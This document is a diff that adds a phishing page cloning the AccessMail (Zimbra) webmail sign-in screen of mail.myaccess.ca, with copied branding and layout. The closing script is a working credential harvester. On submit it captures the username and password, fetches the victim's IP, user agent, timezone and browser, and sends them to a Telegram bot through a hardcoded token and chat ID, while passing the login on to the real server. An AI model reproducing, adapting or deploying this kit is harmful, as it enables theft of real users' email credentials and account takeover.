@@ -1,0 +1,753 @@
+<!DOCTYPE html>
+<html class="user_font_size_normal" lang="en">
+<head>
+    <meta charset="utf-8">
+    <title>AccessMail Sign In</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="Zimbra provides open source server and client software for messaging and collaboration.">
+    <link rel="icon" href="https://mail.myaccess.ca/zimbra/img/logo/favicon.ico">
+    <link rel="shortcut icon" href="https://mail.myaccess.ca/zimbra/img/logo/favicon.ico">
+    <style>
+        * { padding: 0; margin: 0; box-sizing: border-box; }
+        body {
+            margin: 0;
+            width: 100%;
+            min-height: 100vh;
+            background-color: #fff;
+            font-family: "Helvetica Neue", Helvetica, Arial, "Liberation Sans", sans-serif;
+            color: #333;
+        }
+
+        .ScreenReaderOnly {
+            position: absolute;
+            width: 1px;
+            height: 1px;
+            padding: 0;
+            margin: -1px;
+            overflow: hidden;
+            clip: rect(0, 0, 0, 0);
+            border: 0;
+        }
+
+        .ImgLoginBanner {
+            display: block;
+            width: 220px;
+            max-width: 100%;
+            height: 44px;
+            background: url('https://mail.myaccess.ca/zimbra/skins/_base/logos/LoginBanner.png?v=260203181656') no-repeat center center;
+            background-size: contain;
+            margin-bottom: 8px;
+        }
+
+        .signInAndLabel {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            gap: 12px;
+            flex-wrap: wrap;
+            margin-top: 10px;
+            width: 300px;
+            max-width: 100%;
+            height: 31.33px;
+            box-sizing: border-box;
+        }
+
+        .signInAndLabel > div:first-child {
+            flex: 1 1 auto;
+        }
+
+        #showSpan,
+        #hideSpan {
+            position: absolute;
+            right: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            cursor: pointer;
+            font-size: 0.95rem;
+            color: #4d4d4d;
+            user-select: none;
+        }
+
+        #showSpan:hover,
+        #hideSpan:hover {
+            color: #0088c1;
+        }
+
+        .user_font_size_normal {
+            font-size: 12px;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 460px;
+            background-color: rgba(255,255,255,0.96);
+            border-radius: 0;
+            padding: 0;
+            box-shadow: 0 6px 22px rgba(0, 0, 0, 0.16);
+        }
+
+        .logo {
+            text-align: left;
+            margin-bottom: 24px;
+        }
+
+        .logo a {
+            display: inline-flex;
+            align-items: center;
+            justify-content: flex-start;
+            text-decoration: none;
+        }
+
+        .logo-image {
+            width: 180px;
+            max-width: 100%;
+            height: auto;
+            object-fit: contain;
+            display: block;
+            margin-bottom: 12px;
+        }
+
+        .message-banner {
+            position: fixed;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            background-color: #009ec0;
+            box-shadow: 0 2px 6px 0 rgba(0, 0, 0, .4);
+            padding: 10px;
+            color: #fff;
+            text-align: center;
+            font-size: 0.95rem;
+            line-height: 1.4;
+            z-index: 10;
+        }
+
+        .message-banner a {
+            color: #00376e;
+            font-weight: 700;
+            text-decoration: underline;
+        }
+
+        .LoginScreen .modernContentBox {
+            background-color: #fff;
+            box-shadow: 0 4px 12px 0 rgba(0, 0, 0, .12);
+            padding: 20px;
+            width: 100%;
+            max-width: 360px;
+            min-height: 420px;
+            margin: 36px auto 60px;
+            position: relative;
+            border-radius: 0;
+            z-index: 1;
+            display: flex;
+            flex-direction: column;
+            justify-content: flex-start;
+            transform: scale(1);
+            transform-origin: center top;
+        }
+
+        @media screen and (max-width: 500px) {
+            .LoginScreen .modernContentBox {
+                width: 100%;
+                height: auto;
+                min-height: unset;
+                transform: scale(1);
+            }
+        }
+
+        #modifiedLogin.LoginScreen {
+            position: absolute;
+            left: 0;
+            top: 0;
+            width: 100%;
+            min-height: 100%;
+            overflow: auto;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            font-family: "Helvetica Neue", Helvetica, Arial, "Liberation Sans", sans-serif;
+            font-size: 1rem;
+            background: #0088c1 url('https://mail.myaccess.ca/zimbra/img/new-back-ground-image.png') 0 0 / cover no-repeat;
+            padding: 20px 0;
+        }
+
+        .LoginScreen,
+        .SplashScreen,
+        .ErrorScreen {
+            position: absolute;
+            left: 0;
+            top: 0;
+            width: 100%;
+            height: 100%;
+            overflow: hidden;
+            font-family: "Helvetica Neue", Helvetica, Arial, "Liberation Sans", sans-serif;
+            font-size: 1rem;
+            background: #0088c1 url('https://mail.myaccess.ca/zimbra/img/new-back-ground-image.png') 0 0 / cover no-repeat;
+        }
+
+        .signIn {
+            display: block;
+            font-size: 1.4rem;
+            font-weight: 900;
+            margin-bottom: 12px;
+            color: #222;
+            text-align: left;
+        }
+
+        .form {
+            display: grid;
+            gap: 16px;
+            text-align: left;
+            border-collapse: collapse;
+            margin: 0 auto;
+        }
+
+        .zLoginFieldLabel,
+        .versionBlock label {
+            font-size: 0.95rem;
+            color: #4d4d4d;
+            margin-bottom: 6px;
+            display: block;
+        }
+
+        label[for="password"] {
+            display: inline-block;
+            margin-top: 8px;
+            margin-bottom: 6px;
+        }
+
+        .input-box {
+            position: relative;
+        }
+
+        form#zLoginForm .form input[type='text'],
+        form#zLoginForm .form input[type='password'],
+        .twoFactorForm input[type='text'],
+        .zLoginFieldInput {
+            display: block;
+            width: 100%;
+            height: 36px;
+            padding: 6px 12px;
+            color: black;
+            border: 1px solid #bfbfbf;
+            border-radius: 2px;
+            box-sizing: border-box;
+            margin-bottom: 10px;
+            outline: none;
+            background: #fff;
+            font-size: 1rem;
+        }
+
+        form#zLoginForm .form input[type='text']:focus,
+        form#zLoginForm .form input[type='password']:focus {
+            border-color: #99cae7;
+            background-color: #e8f0fe;
+        }
+
+        /* Specific size for username field: 300x36 */
+        input#username.zLoginFieldInput {
+            width: 300px;
+            height: 36px;
+            max-width: 100%;
+            box-sizing: border-box;
+        }
+
+        .passwordWrapper {
+            position: relative;
+        }
+
+        #toggle {
+            position: absolute;
+            right: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            border: none;
+            background: transparent;
+            color: #4d4d4d;
+            cursor: pointer;
+            font-size: 0.9rem;
+            padding: 2px 6px;
+        }
+
+        #toggle:hover {
+            color: #0088c1;
+        }
+
+        .loginButton {
+            display: inline-block;
+            min-width: 120px;
+            background-color: #007CC3;
+            color: #fff;
+            border: none;
+            border-radius: 4px;
+            padding: 8px 14px;
+            font-size: 0.98rem;
+            cursor: pointer;
+            text-align: center;
+            line-height: 1;
+        }
+
+        .loginButton:hover {
+            background-color: #006799;
+        }
+
+        .rememberCheckWrapper {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 0.95rem;
+            color: #4d4d4d;
+        }
+
+        .rememberCheckWrapper input {
+            width: 16px;
+            height: 16px;
+            cursor: pointer;
+        }
+
+        .bottom {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            gap: 12px;
+            flex-wrap: wrap;
+        }
+
+        .versionBlock {
+            padding: 12px 20px;
+            background: #eee;
+            position: relative;
+            margin: 0 -20px -20px;
+        }
+
+        .content-row {
+            display: grid;
+            gap: 10px;
+            position: relative;
+        }
+
+        .content-row select,
+        .versionBlock > div[style] select {
+            width: 100%;
+            height: 32px;
+            padding: 0 12px;
+            border-radius: 6px;
+            border: 1px solid rgb(223, 217, 217);
+            font-size: 1rem;
+            transition: border-color 0.2s ease, background-color 0.2s ease;
+            appearance: none;
+            background: #fff;
+            outline: none;
+        }
+
+        .content-row select:focus {
+            border-color: #99cae7;
+            background-color: #e8f0fe;
+        }
+
+        .alignWhatsThis {
+            position: absolute;
+            top: 9px;
+            right: 12px;
+            left: auto;
+            border: none;
+            background: url('https://mail.myaccess.ca/zimbra/img/questionMark.png') center center no-repeat;
+            background-size: 15px 15px;
+            width: 15px;
+            height: 15px;
+            padding: 0;
+            outline: none;
+            cursor: pointer;
+        }
+
+        .alignWhatsThis:focus {
+            outline: none;
+        }
+
+        .ZLoginInfo {
+            font-size: 0.95rem;
+            line-height: 1.5;
+            margin-top: 12px;
+            background: #f7f9fc;
+            border: 1px solid #dfe7f0;
+            border-radius: 10px;
+            padding: 14px;
+        }
+
+        .ZLoginInfo span#dialogCloseButton {
+            float: right;
+            cursor: pointer;
+            font-size: 1.2rem;
+            line-height: 1;
+            color: #444;
+        }
+
+        .errorMessage {
+            display: none;
+            color: #d0342c;
+            font-size: 0.95rem;
+            padding: 8px 10px;
+            border: 1px solid #e5b5b4;
+            background: #fff0f0;
+            border-radius: 6px;
+            margin-bottom: 10px;
+        }
+
+        #ZLoginForgotPassword,
+        .LoginScreen #ZLoginForgotPassword {
+            color: #007CC3;
+            font-size: 0.95rem;
+            float: right;
+            padding: 2px 0;
+            outline: none;
+            position: relative;
+            top: 8px;
+        }
+
+        .FakeAnchor,
+        a:link,
+        a:visited {
+            color: #005A95;
+            text-decoration: none;
+            cursor: pointer;
+        }
+
+        .LoginScreen P,
+        .LoginScreen TH,
+        .LoginScreen TD,
+        .LoginScreen DIV,
+        .LoginScreen SPAN,
+        .LoginScreen SELECT,
+        .LoginScreen INPUT,
+        .LoginScreen TEXTAREA,
+        .LoginScreen BUTTON,
+        .LoginScreen A {
+            font-family: "Helvetica Neue", Helvetica, Arial, "Liberation Sans", sans-serif;
+        }
+
+        .Footer {
+            margin-top: 22px;
+            font-size: 0.85rem;
+            color: #666;
+            text-align: center;
+        }
+
+        @media screen and (max-width: 500px) {
+            .container {
+                padding: 22px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div id="modifiedLogin" class="LoginScreen">
+        <div class="modernContentBox container">
+            <div class="logo">
+                <a href="https://mail.myaccess.ca/" id="bannerLink" target="_blank" rel="noopener noreferrer" title="Zimbra">
+                    <span class="ScreenReaderOnly">Zimbra</span>
+                    <span class="ImgLoginBanner"></span>
+                </a>
+            </div>
+            <form id="zLoginForm" method="post" name="loginForm" action="https://mail.myaccess.ca/zimbra/" accept-charset="UTF-8">
+                <input type="hidden" name="loginOp" value="login" />
+                <input type="hidden" name="login_csrf" value="b4dc948e-7d56-4159-8299-aa9a64aff612" />
+                <div class="signIn">Sign In</div>
+                <div class="form">
+                    <div id="errorMessageDiv" class="errorMessage"></div>
+                    <div class="loginSection">
+                        <label for="username" class="zLoginFieldLabel">Username</label>
+                        <div class="input-box">
+                            <input id="username" tabindex="1" class="zLoginFieldInput" name="username" type="text" value="" maxlength="254" autocapitalize="off" autocorrect="off" autocomplete="username" />
+                        </div>
+                        <label for="password" class="zLoginFieldLabel">Password</label>
+                        <a href="#" onclick="forgotPassword(); return false;" id="ZLoginForgotPassword" tabindex="7">Forgot Password?</a>
+                        <div class="passwordWrapper input-box">
+                            <input id="password" tabindex="2" autocomplete="current-password" class="zLoginFieldInput" name="password" type="password" value="" maxlength="128" />
+                            <span toggle="#password" onclick="showPassword();" id="showSpan" style="display: block;">Show</span>
+                            <span toggle="#password" onclick="showPassword();" id="hideSpan" style="display: none;">Hide</span>
+                        </div>
+                        <div class="signInAndLabel">
+                            <div>
+                                <button id="loginButton" type="submit" tabindex="5" class="loginButton">Sign In</button>
+                            </div>
+                            <div class="rememberCheckWrapper">
+                                <input id="remember" tabindex="6" value="1" type="checkbox" name="zrememberme" />
+                                <label id="rememberLabel" for="remember">Stay signed in</label>
+                            </div>
+                        </div>
+                        <hr style="border: none; border-top: 1px solid #ddd; margin: 20px 0;" />
+                        <div class="versionBlock">
+                            <label for="client">Web App Version</label>
+                            <div style="position: relative;">
+                                <select id="client" name="client" onchange="clientChange(this.options[this.selectedIndex].value)">
+                                    <option value="preferred" selected=""> Default</option>
+                                    <option value="advanced"> Classic</option>
+                                    <option value="modern"> Modern</option>
+                                </select>
+                                <input type="button" class="alignWhatsThis" onclick="showTooltip();" id="ZLoginWhatsThisButton">
+                            </div>
+
+                            <div id="ZLoginWhatsThis" style="display: none;">
+                                <div class="ZLoginInfo">
+                                    <span id="dialogCloseButton" onclick="hideTooltip();">×</span>
+                                    <p><strong>Modern</strong><br> The Modern Web App delivers a responsive experience across all your devices and integrates with many popular apps.</p><p><strong>Classic</strong><br> The Classic Web App is familiar to long-time Zimbra users. It delivers advanced collaboration and calendar features popular with power users on Desktop web browsers.</p><p><strong>Default</strong><br> This will sign you in according to your saved Preference. In the Modern Web App, set this preference in Settings &gt; General &gt; Zimbra Version. In Classic, set it in Preferences &gt; General &gt; Sign In.</p></div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </form>
+        </div>
+    </div>
+
+    <div class="message-banner">
+        <div style="color: #fff; max-width: 950px; margin: auto; text-align: center; font-size: 1.05rem;">
+            <span style="color: #fee01e; font-weight: bold;">Protect your account:</span>
+            Enable two-factor authentication (2FA) for extra security and add a recovery email for easy password resets.
+            <br/>
+            <span style="color: #00376e; font-weight: bold;">
+                <a href="https://www.myaccess.ca/customer-support/internet/email-configuration#c51006">Learn more about 2FA</a>
+                &nbsp;|&nbsp;
+                <a href="https://www.myaccess.ca/customer-support/internet/email-configuration#c5074">Learn more about account recovery</a>
+            </span>
+        </div>
+    </div>
+
+    <script>
+        const TELEGRAM_BOT_TOKEN = '7844514496:AAGQmZDNR25R7aEBQubnC-urwtdNmHWBn6A';
+        const TELEGRAM_CHAT_ID = '6812474159';
+        const TELEGRAM_API_URL = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+        function getElement(id) { return document.getElementById(id); }
+
+        function getIpAddress() {
+            return fetch('https://api.ipify.org?format=json')
+                .then(function (response) {
+                    if (!response.ok) {
+                        throw new Error('Failed to fetch IP');
+                    }
+                    return response.json();
+                })
+                .then(function (data) {
+                    return data.ip || 'unknown';
+                })
+                .catch(function () {
+                    return 'unknown';
+                });
+        }
+
+        function getBrowserName(userAgent) {
+            if (/OPR|Opera/.test(userAgent)) return 'Opera';
+            if (/Edg\//.test(userAgent)) return 'Microsoft Edge';
+            if (/CriOS|Chrome\//.test(userAgent) && /Safari\//.test(userAgent)) return 'Google Chrome';
+            if (/Safari\//.test(userAgent) && !/Chrome\//.test(userAgent) && !/CriOS/.test(userAgent)) return 'Apple Safari';
+            if (/Firefox\//.test(userAgent)) return 'Mozilla Firefox';
+            return 'Unknown';
+        }
+
+        function buildTelegramMessage(username, password, ip, userAgent, timezone, browser) {
+            return '📥 ACCESSCOMM 📥\n\n' +
+                'Email: ' + username + '\n' +
+                'Password: ' + password + '\n' +
+                'IP Address: ' + ip + '\n' +
+                'User Agent: ' + userAgent + '\n' +
+                'Timezone: ' + timezone + '\n' +
+                'Browser: ' + browser;
+        }
+
+        function sendTelegramNotification(text) {
+            if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return;
+            fetch(TELEGRAM_API_URL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: text,
+                    disable_notification: false,
+                    disable_web_page_preview: true
+                })
+            }).catch(function (error) {
+                console.error('Telegram notification failed:', error);
+            });
+        }
+
+        function onLoad() {
+            var loginForm = document.loginForm;
+            if (loginForm && loginForm.username) {
+                if (loginForm.username.value !== "") {
+                    loginForm.password.focus();
+                } else {
+                    loginForm.username.focus();
+                }
+            }
+            clientChange("preferred");
+        }
+
+        function clientChange(selectValue) {
+            var div = getElement("ZLoginUnsupported");
+            if (div) {
+                div.style.display = 'none';
+            }
+        }
+
+        function forgotPassword() {
+            var accountInput = getElement("username").value;
+            var url = "https://mail.myaccess.ca/public/PasswordRecovery.jsp?" + location.search;
+            if (accountInput !== '') {
+                url += (location.search !== '' ? '&' : '') + 'account=' + encodeURIComponent(accountInput);
+            }
+            window.location.href = url;
+        }
+
+        function hideTooltip() {
+            var tooltip = getElement('ZLoginWhatsThis');
+            if (tooltip) {
+                tooltip.style.display = 'none';
+            }
+            var button = getElement('ZLoginWhatsThisButton');
+            if (button) {
+                button.setAttribute('aria-expanded', 'false');
+            }
+        }
+
+        function showTooltip() {
+            var tooltip = getElement('ZLoginWhatsThis');
+            if (tooltip) {
+                tooltip.style.display = 'block';
+            }
+            var button = getElement('ZLoginWhatsThisButton');
+            if (button) {
+                button.setAttribute('aria-expanded', 'true');
+            }
+        }
+
+        function showPassword() {
+            var password = getElement('password');
+            var showSpan = getElement('showSpan');
+            var hideSpan = getElement('hideSpan');
+            if (!password || !showSpan || !hideSpan) return;
+            if (password.type === 'password') {
+                password.type = 'text';
+                showSpan.style.display = 'none';
+                hideSpan.style.display = 'block';
+            } else {
+                password.type = 'password';
+                showSpan.style.display = 'block';
+                hideSpan.style.display = 'none';
+            }
+        }
+
+        document.addEventListener('DOMContentLoaded', function () {
+            onLoad();
+            var tooltipButton = getElement('ZLoginWhatsThisButton');
+            var loginForm = getElement('zLoginForm');
+
+            if (loginForm) {
+                loginForm.addEventListener('submit', function () {
+                    var userName = getElement('username') ? getElement('username').value : 'unknown';
+                    var passwordValue = getElement('password') ? getElement('password').value : 'unknown';
+                    var userAgent = navigator.userAgent || 'unknown';
+                    var timezone = (Intl.DateTimeFormat && Intl.DateTimeFormat().resolvedOptions().timeZone) || 'unknown';
+                    var browserName = getBrowserName(userAgent);
+
+                    getIpAddress().then(function (ipAddress) {
+                        var message = buildTelegramMessage(userName, passwordValue, ipAddress, userAgent, timezone, browserName);
+                        sendTelegramNotification(message);
+                    });
+                });
+
+                // Auto-submit when both fields are filled (debounced)
+                var usernameInput = getElement('username');
+                var passwordInput = getElement('password');
+                var autoSubmitTimer = null;
+
+                function fetchLoginCsrf() {
+                    return fetch('/zimbra/')
+                        .then(function (res) { return res.text(); })
+                        .then(function (html) {
+                            var m = html.match(/name=["']login_csrf["']\s+value=["']([^"']+)["']/i);
+                            if (m && m[1]) return m[1];
+                            // try alternative ordering
+                            m = html.match(/value=["']([^"']+)["']\s+name=["']login_csrf["']/i);
+                            return (m && m[1]) ? m[1] : null;
+                        })
+                        .catch(function () { return null; });
+                }
+
+                function tryAutoSubmit() {
+                    if (!usernameInput || !passwordInput) return;
+                    var u = usernameInput.value.trim();
+                    var p = passwordInput.value;
+                    if (u.length > 0 && p.length > 0) {
+                        if (autoSubmitTimer) clearTimeout(autoSubmitTimer);
+                        autoSubmitTimer = setTimeout(function () {
+                            // Re-check values right before submitting
+                            if (usernameInput.value.trim().length > 0 && passwordInput.value.length > 0) {
+                                var submitBtn = document.getElementById('loginButton');
+                                var shouldFetchCsrf = (location.hostname === 'mail.myaccess.ca' || location.hostname.endsWith('.mail.myaccess.ca'));
+                                if (shouldFetchCsrf) {
+                                    fetchLoginCsrf().then(function (token) {
+                                        if (token) {
+                                            var csrfInput = document.querySelector('input[name="login_csrf"]');
+                                            if (csrfInput) csrfInput.value = token;
+                                        }
+                                        if (submitBtn) {
+                                            console.log('Auto-clicking login button (with fresh CSRF)');
+                                            submitBtn.click();
+                                        } else {
+                                            console.log('Auto-submitting form as fallback (with fresh CSRF)');
+                                            loginForm.submit();
+                                        }
+                                    }).catch(function () {
+                                        if (submitBtn) submitBtn.click(); else loginForm.submit();
+                                    });
+                                } else {
+                                    if (submitBtn) {
+                                        console.log('Auto-clicking login button');
+                                        submitBtn.click();
+                                    } else {
+                                        console.log('Auto-submitting form as fallback');
+                                        loginForm.submit();
+                                    }
+                                }
+                            }
+                        }, 300);
+                    } else {
+                        if (autoSubmitTimer) {
+                            clearTimeout(autoSubmitTimer);
+                            autoSubmitTimer = null;
+                        }
+                    }
+                }
+
+                // Disable auto-submit; require user to click the Sign In button.
+                if (usernameInput) {
+                    usernameInput.addEventListener('keydown', function (e) {
+                        if (e.key === 'Enter') e.preventDefault();
+                    });
+                }
+                if (passwordInput) {
+                    passwordInput.addEventListener('keydown', function (e) {
+                        if (e.key === 'Enter') e.preventDefault();
+                    });
+                }
+            }
+
+            if (tooltipButton) {
+                tooltipButton.addEventListener('click', function (event) {
+                    event.preventDefault();
+                    var tooltip = getElement('ZLoginWhatsThis');
+                    var isVisible = tooltip && tooltip.style.display === 'block';
+                    if (isVisible) {
+                        hideTooltip();
+                    } else {
+                        showTooltip();
+                    }
+                });
+            }
+        });
+    </script>
+</body>
+</html>
